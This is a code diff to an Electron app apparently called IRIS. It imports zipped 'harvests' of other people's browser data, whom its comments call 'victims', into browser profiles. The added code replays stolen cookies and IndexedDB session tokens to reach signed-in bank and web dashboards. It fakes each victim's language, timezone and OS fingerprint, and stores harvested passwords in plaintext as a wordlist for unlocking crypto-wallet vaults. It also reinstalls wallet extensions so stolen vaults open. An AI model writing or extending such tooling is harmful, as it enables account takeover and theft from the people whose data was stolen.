@@ -2,12 +2,27 @@ import crypto from "crypto";
 import fs from "fs";
 import path from "path";
 import { execFileSync } from "child_process";
-import AdmZip from "adm-zip";
 import Database from "better-sqlite3";
 import { app } from "electron";
 import { CookieParser } from "../cookies";
-import { cookiesRepository, extensionsRepository, profilesRepository } from "../db/repositories";
+import { openZip, zipNeedsPassword, type ZipArchive } from "../cookies/zipArchive";
+import { cookiesRepository, extensionsRepository, foldersRepository, profilesRepository } from "../db/repositories";
+import { FingerprintGenerator } from "../fingerprint";
+import { findCountry } from "../../shared/geo";
+import { clampProfileName } from "../../shared/limits";
+import type { FingerprintGeo } from "@shared/fingerprint";
+import {
+  applyLanguageList,
+  applySourceOs,
+  firstLanguage,
+  isBoundGoogleSession,
+  localeFromPreferences,
+  timezoneForOffset
+} from "./locale";
 import type {
+  BrowserDataBulkImportOptions,
+  BrowserDataBulkImportResult,
+  BrowserDataBulkProfileResult,
   BrowserDataCatalog,
   BrowserDataImportOptions,
   BrowserDataImportResult,
@@ -27,7 +42,15 @@ const DATA_ROOT_FILES = new Set([
   "Shortcuts"
 ]);
 
-const STORAGE_DIRS = ["Local Storage", "Session Storage"];
+// Per-origin session stores. IndexedDB and extension storage often hold the
+// token an SPA or bank dashboard checks before showing a signed-in view.
+const STORAGE_DIRS = [
+  "Local Storage",
+  "Session Storage",
+  "IndexedDB",
+  "Local Extension Settings",
+  "Service Worker"
+];
 
 function normalize(name: string): string {
   return name.replace(/\\/g, "/");
@@ -38,18 +61,34 @@ function numberOrZero(value: unknown): number {
   return Number.isFinite(n) ? n : 0;
 }
 
-function findEntry(zip: AdmZip, entryName: string) {
-  const target = normalize(entryName);
-  return zip.getEntries().find((entry) => normalize(entry.entryName) === target);
+function browserIcon(browser: string): string {
+  switch (browser.toLowerCase()) {
+    case "chrome":
+    case "chromium":
+      return "🌐";
+    case "firefox":
+      return "🦊";
+    case "edge":
+      return "🌊";
+    case "brave":
+      return "🦁";
+    case "opera":
+    case "opera gx":
+      return "🎭";
+    default:
+      return "🧭";
+  }
 }
 
-function readJsonEntry(zip: AdmZip, entryName: string): any {
-  // Compress-Archive on Windows can store "Chrome\Default\cookies.json";
-  // AdmZip's getEntry is exact, so normalise both sides.
-  const entry = findEntry(zip, entryName);
-  if (!entry) return null;
+async function readJsonEntry(zip: ZipArchive, entryName: string): Promise<any> {
+  // Compress-Archive on Windows can store "Chrome\Default\cookies.json", so
+  // the archive normalises separators on both sides.
+  if (!zip.has(entryName)) return null;
   try {
-    return JSON.parse(entry.getData().toString("utf8"));
+    // PowerShell's UTF8 writer adds a BOM; Chrome does not. Strip it so a
+    // hand-made or older harvest still yields a Preferences object.
+    const text = (await zip.read(entryName)).toString("utf8").replace(/^\uFEFF/, "");
+    return JSON.parse(text);
   } catch {
     return null;
   }
@@ -134,9 +173,22 @@ function encryptV10(key: Buffer, plaintext: Buffer): Buffer {
 }
 
 export class BrowserDataService {
-  inspectZip(zipPath: string): BrowserDataCatalog {
-    const zip = new AdmZip(zipPath);
-    const manifest = readJsonEntry(zip, "manifest.json") || {};
+  async inspectZip(zipPath: string, password?: string): Promise<BrowserDataCatalog> {
+    const zipName = path.basename(zipPath);
+    if (!password && (await zipNeedsPassword(zipPath))) {
+      // Listing works, but nothing can be read until the user supplies the key.
+      return { zipPath, zipName, profiles: [], locked: true };
+    }
+    const zip = await openZip(zipPath, password);
+    try {
+      return await this.inspectArchive(zip, zipPath, zipName);
+    } finally {
+      await zip.close();
+    }
+  }
+
+  private async inspectArchive(zip: ZipArchive, zipPath: string, zipName: string): Promise<BrowserDataCatalog> {
+    const manifest = (await readJsonEntry(zip, "manifest.json")) || {};
     const profiles: BrowserDataProfile[] = [];
 
     const fromManifest = Array.isArray(manifest.browsers) ? manifest.browsers : [];
@@ -155,7 +207,12 @@ export class BrowserDataService {
         addresses: numberOrZero(row.addresses),
         extensions: numberOrZero(row.extensions),
         passwords: numberOrZero(row.passwords),
-        hasData: false
+        hasData: false,
+        locale: typeof row.locale === "string" && row.locale.trim() ? row.locale.trim() : undefined,
+        languages: typeof row.languages === "string" && row.languages.trim() ? row.languages.trim() : undefined,
+        timezone: typeof row.timezone === "string" && row.timezone.trim() ? row.timezone.trim() : undefined,
+        utcOffsetMinutes: Number.isFinite(Number(row.utcOffsetMinutes)) ? Number(row.utcOffsetMinutes) : undefined,
+        boundSession: Boolean(row.boundSession)
       });
     }
 
@@ -163,8 +220,8 @@ export class BrowserDataService {
     // <browser>/<profile>/cookies.json entries.
     if (profiles.length === 0) {
       const seen = new Set<string>();
-      for (const entry of zip.getEntries()) {
-        const name = normalize(entry.entryName);
+      for (const entry of zip.entries) {
+        const name = entry.name;
         const match = name.match(/^([^/]+)\/([^/]+)\/cookies\.json$/);
         if (!match) continue;
         const folder = `${match[1]}/${match[2]}`;
@@ -188,28 +245,250 @@ export class BrowserDataService {
       }
     }
 
-    const entryNames = new Set(zip.getEntries().map((entry) => normalize(entry.entryName)));
+    const entryNames = zip.entries.map((entry) => entry.name);
     for (const profile of profiles) {
       const prefix = `${profile.folder}/data/`;
-      profile.hasData = Array.from(entryNames).some((name) => name.startsWith(prefix));
-      if (profile.cookies === 0) {
-        const cookies = readJsonEntry(zip, `${profile.folder}/cookies.json`);
-        const list = Array.isArray(cookies) ? cookies : cookies?.cookies;
-        if (Array.isArray(list)) profile.cookies = list.length;
+      profile.hasData = entryNames.some((name) => name.startsWith(prefix));
+
+      let cookieList: any[] | undefined;
+      if (profile.cookies === 0 || profile.boundSession === undefined) {
+        const cookies = await readJsonEntry(zip, `${profile.folder}/cookies.json`);
+        cookieList = Array.isArray(cookies) ? cookies : cookies?.cookies;
+        if (Array.isArray(cookieList) && profile.cookies === 0) profile.cookies = cookieList.length;
+      }
+
+      // Older harvests (and hand-made zips) have no locale in the manifest;
+      // read the copied Preferences so the profile still speaks the victim's
+      // language instead of a random one.
+      if (!profile.locale) {
+        const preferences = await readJsonEntry(zip, `${profile.folder}/data/Preferences`);
+        const intl = localeFromPreferences(preferences);
+        if (intl) {
+          profile.locale = intl.locale;
+          profile.languages = intl.languages;
+        }
+      }
+
+      if (profile.boundSession === undefined && Array.isArray(cookieList)) {
+        profile.boundSession = isBoundGoogleSession(cookieList);
       }
     }
 
     return {
       zipPath,
-      zipName: path.basename(zipPath),
+      zipName,
       hostname: manifest.hostname,
+      os: typeof manifest.os === "string" ? manifest.os : undefined,
       collectedAt: manifest.collectedAt,
       profiles
     };
   }
 
+  /** Build the locale/timezone the victim actually used. */
+  private geoFromProfile(profile: BrowserDataProfile): FingerprintGeo | undefined {
+    const locale = firstLanguage(profile.locale) || firstLanguage(profile.languages);
+    if (!locale) return undefined;
+    const normalized = locale.replace(/_/g, "-");
+    const countryCode = normalized.split("-").pop()?.toUpperCase();
+    const country = findCountry(countryCode);
+    const timezone =
+      profile.timezone || country?.timezone || timezoneForOffset(profile.utcOffsetMinutes);
+    return { locale: normalized, timezone, country: country?.name };
+  }
+
+  /** Expected egress geography for the profile's country tag. */
+  private expectedGeoFromProfile(
+    profile: BrowserDataProfile,
+    geo?: FingerprintGeo
+  ): Record<string, unknown> | undefined {
+    const locale = geo?.locale || firstLanguage(profile.locale);
+    if (!locale) return undefined;
+    const countryCode = locale.split("-").pop()?.toUpperCase();
+    const country = findCountry(countryCode);
+    if (!countryCode && !geo?.timezone) return undefined;
+    return {
+      country: country?.name || geo?.country,
+      countryCode,
+      timezone: geo?.timezone || country?.timezone
+    };
+  }
+
+  /**
+   * Import every browser/profile in a harvest zip as its own IRIS profile.
+   * Browsers are grouped into folders so Chrome's "Default", "Profile 2"…
+   * and Firefox's default release do not all land in one flat list.
+   */
+  async importAllFromZip(options: BrowserDataBulkImportOptions): Promise<BrowserDataBulkImportResult> {
+    const catalog = await this.inspectZip(options.zipPath, options.password);
+    const wanted = new Set((options.folders || []).map((folder) => normalize(folder)));
+    const selected = catalog.profiles.filter(
+      (profile) => wanted.size === 0 || wanted.has(normalize(profile.folder))
+    );
+    const groupName =
+      (options.groupName || catalog.hostname || catalog.zipName.replace(/\.zip$/i, "")).trim() || "Browser harvest";
+    const result: BrowserDataBulkImportResult = { groupName, profiles: [], warnings: [] };
+
+    if (selected.length === 0) {
+      result.warnings.push(
+        catalog.locked
+          ? "That zip is password protected. Enter its password and import again."
+          : "That zip has no browser profiles IRIS can read."
+      );
+      return result;
+    }
+
+    const existingProfiles = profilesRepository.list();
+    const names = new Set(existingProfiles.map((profile) => profile.name.toLowerCase()));
+    const folders = foldersRepository.list();
+    const folderByBrowser = new Map<string, string>();
+    const folderColors: Record<string, string> = {
+      chrome: "#f59e0b",
+      chromium: "#f59e0b",
+      edge: "#0ea5e9",
+      brave: "#f97316",
+      firefox: "#f97316",
+      opera: "#ef4444",
+      vivaldi: "#ef4444",
+      yandex: "#ef4444"
+    };
+
+    const ensureFolder = (browser: string): string => {
+      const key = browser.toLowerCase();
+      const cached = folderByBrowser.get(key);
+      if (cached) return cached;
+      const name = `${groupName} · ${browser}`;
+      const existing = folders.find((folder) => folder.name.toLowerCase() === name.toLowerCase());
+      const folder = existing || foldersRepository.create({ name, color: folderColors[key] || "#6366f1" });
+      if (!existing) folders.push(folder);
+      folderByBrowser.set(key, folder.id);
+      return folder.id;
+    };
+
+    const uniqueName = (base: string): string => {
+      const cleaned = base.replace(/\s+/g, " ").trim() || "Browser profile";
+      if (!names.has(cleaned.toLowerCase())) {
+        names.add(cleaned.toLowerCase());
+        return cleaned;
+      }
+      for (let index = 2; index < 1000; index++) {
+        const candidate = `${cleaned} (${index})`;
+        if (!names.has(candidate.toLowerCase())) {
+          names.add(candidate.toLowerCase());
+          return candidate;
+        }
+      }
+      const fallback = `${cleaned} (${Date.now()})`;
+      names.add(fallback.toLowerCase());
+      return fallback;
+    };
+
+    const generator = new FingerprintGenerator();
+
+    for (const profile of selected) {
+      try {
+        const rawName = `${profile.browser} · ${profile.profile}`;
+        const expectedName = clampProfileName(rawName) || rawName;
+        // Re-importing the same harvest refreshes the existing profiles
+        // instead of creating "Chrome · Default (2)" every time.
+        const already = existingProfiles.find(
+          (existing) =>
+            existing.machine_hostname === groupName &&
+            existing.source_browser === profile.browser.toLowerCase() &&
+            existing.name === expectedName
+        );
+        const name = already ? already.name : uniqueName(expectedName);
+        const geo = this.geoFromProfile(profile);
+        const fingerprint = applyLanguageList(
+          applySourceOs(generator.generate("random", undefined, undefined, geo), catalog.os),
+          profile.languages || profile.locale
+        );
+        const expectedGeo = this.expectedGeoFromProfile(profile, geo);
+        const created =
+          already ||
+          profilesRepository.create({
+            name,
+            note: `Imported from ${catalog.zipName}${catalog.hostname ? ` on ${catalog.hostname}` : ""}\nBrowser: ${profile.browser}\nProfile: ${profile.profile}\nSource folder: ${profile.folder}${
+              geo ? `\nLanguage: ${geo.locale}${geo.timezone ? ` · ${geo.timezone}` : ""}` : ""
+            }`,
+            folder_id: ensureFolder(profile.browser),
+            status: "stopped",
+            // A stored manual fingerprint makes every Start reuse the
+            // victim's language/timezone instead of drawing a new one.
+            fingerprint_mode: geo ? "manual" : "random",
+            fingerprint_json: JSON.stringify(fingerprint),
+            expected_geo_json: expectedGeo ? JSON.stringify(expectedGeo) : undefined,
+            source_browser: profile.browser.toLowerCase(),
+            machine_hostname: groupName,
+            imported_at: Date.now(),
+            icon: browserIcon(profile.browser)
+          });
+        if (already) {
+          // A re-import refreshes the profile. Replace the old random
+          // fingerprint so the victim's language/timezone is used from now on.
+          profilesRepository.update(already.id, {
+            fingerprint_mode: geo ? "manual" : already.fingerprint_mode,
+            fingerprint_json: JSON.stringify(fingerprint),
+            expected_geo_json: expectedGeo ? JSON.stringify(expectedGeo) : already.expected_geo_json
+          });
+        } else {
+          existingProfiles.push(created);
+        }
+
+        const imported = await this.importFromZip({
+          zipPath: options.zipPath,
+          password: options.password,
+          folder: profile.folder,
+          profileId: created.id,
+          copyHistory: options.copyHistory,
+          copyBookmarks: options.copyBookmarks,
+          copyAutofill: options.copyAutofill,
+          copyExtensions: options.copyExtensions,
+          copyStorage: options.copyStorage,
+          importCookies: options.importCookies
+        });
+
+        try {
+          const dir = path.join(app.getPath("userData"), "profiles", created.id);
+          fs.mkdirSync(dir, { recursive: true });
+          fs.writeFileSync(path.join(dir, "cookies-pending"), String(Date.now()), "utf8");
+        } catch {
+          // The cookies are already in the DB; the marker only forces the next
+          // launch to apply them over Chrome's own jar.
+        }
+
+        const row: BrowserDataBulkProfileResult = {
+          profileId: created.id,
+          name,
+          folder: profile.folder,
+          browser: profile.browser,
+          profile: profile.profile,
+          imported
+        };
+        result.profiles.push(row);
+        if (profile.boundSession) {
+          result.warnings.push(
+            `${profile.folder}: Google's session is device-bound (Chrome 146+). Google may ask you to sign in again on this machine; sign in once inside IRIS (or re-harvest with Device Bound Sessions disabled) for a portable session.`
+          );
+        }
+        result.warnings.push(...imported.warnings.map((warning) => `${profile.folder}: ${warning}`));
+      } catch (error: any) {
+        result.warnings.push(`${profile.folder}: ${error?.message || error}`);
+      }
+    }
+
+    return result;
+  }
+
   async importFromZip(options: BrowserDataImportOptions): Promise<BrowserDataImportResult> {
-    const zip = new AdmZip(options.zipPath);
+    const zip = await openZip(options.zipPath, options.password);
+    try {
+      return await this.importFromArchive(zip, options);
+    } finally {
+      await zip.close();
+    }
+  }
+
+  private async importFromArchive(zip: ZipArchive, options: BrowserDataImportOptions): Promise<BrowserDataImportResult> {
     const prefix = `${normalize(options.folder).replace(/\/+$/, "")}/`;
     const result: BrowserDataImportResult = {
       filesCopied: 0,
@@ -224,6 +503,7 @@ export class BrowserDataService {
       cards: 0,
       addresses: 0,
       passwords: 0,
+      wallets: [],
       warnings: []
     };
 
@@ -250,10 +530,10 @@ export class BrowserDataService {
     const browserName = options.folder.split("/")[0].toLowerCase();
     const isChromium = ["chrome", "chrome beta", "chromium", "edge", "brave", "avast", "opera", "opera gx", "vivaldi", "yandex"].includes(browserName);
 
-    for (const entry of zip.getEntries()) {
+    for (const entry of zip.entries) {
       if (!isChromium) break;
-      if (entry.isDirectory) continue;
-      const entryName = normalize(entry.entryName);
+      if (entry.directory) continue;
+      const entryName = entry.name;
       if (!entryName.startsWith(`${prefix}data/`)) continue;
       const relative = entryName.slice(`${prefix}data/`.length);
       const top = relative.split("/")[0];
@@ -269,28 +549,26 @@ export class BrowserDataService {
 
       const destination = path.join(targetDefault, ...relative.split("/"));
       fs.mkdirSync(path.dirname(destination), { recursive: true });
-      const data = entry.getData();
+      const data = await zip.read(entryName);
       fs.writeFileSync(destination, data);
       result.filesCopied++;
       result.bytesCopied += data.length;
     }
 
     if (copyExtensions) {
-      result.extensionsImported = this.importExtensions(zip, prefix, options.profileId, result);
+      result.extensionsImported = await this.importExtensions(zip, prefix, options.profileId, result);
     }
 
     if (options.importCookies !== false) {
-      const cookiesJson = readJsonEntry(zip, `${prefix}cookies.json`);
+      const cookiesJson = await readJsonEntry(zip, `${prefix}cookies.json`);
       const rawList = Array.isArray(cookiesJson) ? cookiesJson : cookiesJson?.cookies;
       let parsed = null;
       if (Array.isArray(rawList)) {
         const content = JSON.stringify({ cookies: rawList, origins: [] });
         parsed = await new CookieParser().parse(content, "cookies.json");
-      } else {
-        const textEntry = findEntry(zip, `${prefix}cookies.txt`);
-        if (textEntry) {
-          parsed = await new CookieParser().parse(textEntry.getData().toString("utf8"), "cookies.txt");
-        }
+      } else if (zip.has(`${prefix}cookies.txt`)) {
+        const text = await zip.read(`${prefix}cookies.txt`);
+        parsed = await new CookieParser().parse(text.toString("utf8"), "cookies.txt");
       }
       if (parsed) {
         const imported = cookiesRepository.batchUpsert(options.profileId, parsed.cookies, "overwrite");
@@ -300,9 +578,9 @@ export class BrowserDataService {
       }
     }
 
-    const history = readJsonEntry(zip, `${prefix}history.json`);
+    const history = await readJsonEntry(zip, `${prefix}history.json`);
     if (Array.isArray(history)) result.history = history.length;
-    const bookmarks = readJsonEntry(zip, `${prefix}bookmarks.json`);
+    const bookmarks = await readJsonEntry(zip, `${prefix}bookmarks.json`);
     if (Array.isArray(bookmarks)) {
       result.bookmarks = bookmarks.length;
       if (bookmarks.length > 0) {
@@ -315,12 +593,12 @@ export class BrowserDataService {
         }
       }
     }
-    const autofill = readJsonEntry(zip, `${prefix}autofill.json`);
+    const autofill = await readJsonEntry(zip, `${prefix}autofill.json`);
     if (Array.isArray(autofill)) result.autofill = autofill.length;
-    const cards = readJsonEntry(zip, `${prefix}cards.json`);
-    const addresses = readJsonEntry(zip, `${prefix}addresses.json`);
+    const cards = await readJsonEntry(zip, `${prefix}cards.json`);
+    const addresses = await readJsonEntry(zip, `${prefix}addresses.json`);
     if (Array.isArray(addresses)) result.addresses = addresses.length;
-    const passwords = readJsonEntry(zip, `${prefix}passwords.json`);
+    const passwords = await readJsonEntry(zip, `${prefix}passwords.json`);
 
     // The native Web Data / Login Data files were encrypted with the source
     // machine's Chrome key. Rewrite their rows with this profile's key so the
@@ -338,6 +616,30 @@ export class BrowserDataService {
     } else {
       if (Array.isArray(cards)) result.cards = cards.length;
       if (Array.isArray(passwords)) result.passwords = passwords.length;
+    }
+
+    // Keep the plaintext harvest logins next to the profile. Chrome stores its
+    // Login Data encrypted, so this file is what the wallet-vault panel uses
+    // as a ready-made wordlist when a wallet password is reused.
+    if (Array.isArray(passwords) && passwords.length > 0) {
+      try {
+        const dir = path.join(app.getPath("userData"), "profiles", options.profileId);
+        fs.mkdirSync(dir, { recursive: true });
+        const plain = passwords
+          .map((item: any) => ({
+            url: String(item?.url || ""),
+            user: String(item?.user || item?.username || ""),
+            password: String(item?.password || "")
+          }))
+          .filter((item) => item.password.length > 0);
+        fs.writeFileSync(
+          path.join(dir, "harvest-passwords.json"),
+          JSON.stringify(plain, null, 2),
+          "utf8"
+        );
+      } catch {
+        // The panel can still accept a wordlist by hand.
+      }
     }
 
     return result;
@@ -503,23 +805,31 @@ export class BrowserDataService {
     return imported;
   }
 
-  private importExtensions(
-    zip: AdmZip,
+  private async importExtensions(
+    zip: ZipArchive,
     prefix: string,
     profileId: string,
     result: BrowserDataImportResult
-  ): number {
+  ): Promise<number> {
     const root = `${prefix}data/Extensions/`;
     const ids = new Set<string>();
-    for (const entry of zip.getEntries()) {
-      const name = normalize(entry.entryName);
+    for (const entry of zip.entries) {
+      const name = entry.name;
       if (!name.startsWith(root)) continue;
       const rest = name.slice(root.length);
       const id = rest.split("/")[0];
       if (id) ids.add(id);
     }
 
-    if (ids.size === 0) return 0;
+    // Wallets are 50-80 MB, so their code is not copied into the zip. The
+    // manifest lists them; IRIS installs them from the Web Store on launch
+    // and the harvested vault store supplies the locked wallet data.
+    const listed = await readJsonEntry(zip, `${prefix}extensions.json`);
+    const walletEntries = (Array.isArray(listed) ? listed : []).filter(
+      (item: any) => item && item.wallet && item.id
+    );
+
+    if (ids.size === 0 && walletEntries.length === 0) return 0;
 
     const cacheRoot = path.join(app.getPath("userData"), "extensions", "imported");
     const existing = extensionsRepository.list();
@@ -533,14 +843,14 @@ export class BrowserDataService {
       fs.rmSync(target, { recursive: true, force: true });
       fs.mkdirSync(target, { recursive: true });
 
-      for (const entry of zip.getEntries()) {
-        if (entry.isDirectory) continue;
-        const name = normalize(entry.entryName);
+      for (const entry of zip.entries) {
+        if (entry.directory) continue;
+        const name = entry.name;
         if (!name.startsWith(`${root}${id}/`)) continue;
         const relative = name.slice(`${root}${id}/`.length);
         const destination = path.join(target, ...relative.split("/"));
         fs.mkdirSync(path.dirname(destination), { recursive: true });
-        fs.writeFileSync(destination, entry.getData());
+        fs.writeFileSync(destination, await zip.read(name));
       }
 
       const manifestDir = findManifestDir(target);
@@ -567,6 +877,34 @@ export class BrowserDataService {
           url: `https://chromewebstore.google.com/detail/${id}`
         });
         existing.push(record);
+      }
+      if (!assignments.has(record.id)) {
+        assignments.add(record.id);
+        imported++;
+      }
+    }
+
+    // Wallet code that was too large for the archive: install it by Web Store
+    // id. Its storage was copied above, so the extension opens locked with the
+    // victim's existing vault instead of a fresh "create wallet" screen.
+    for (const item of walletEntries) {
+      const id = String(item.id);
+      result.wallets.push(String(item.name || id));
+      if (ids.has(id)) continue;
+      const url = `https://chromewebstore.google.com/detail/${id}`;
+      let record = existing.find((entry) => entry.url === url);
+      if (!record) {
+        try {
+          record = extensionsRepository.create({
+            name: String(item.name || id),
+            version: String(item.version || ""),
+            source: "webstore",
+            url
+          });
+          existing.push(record);
+        } catch {
+          continue;
+        }
       }
       if (!assignments.has(record.id)) {
         assignments.add(record.id);
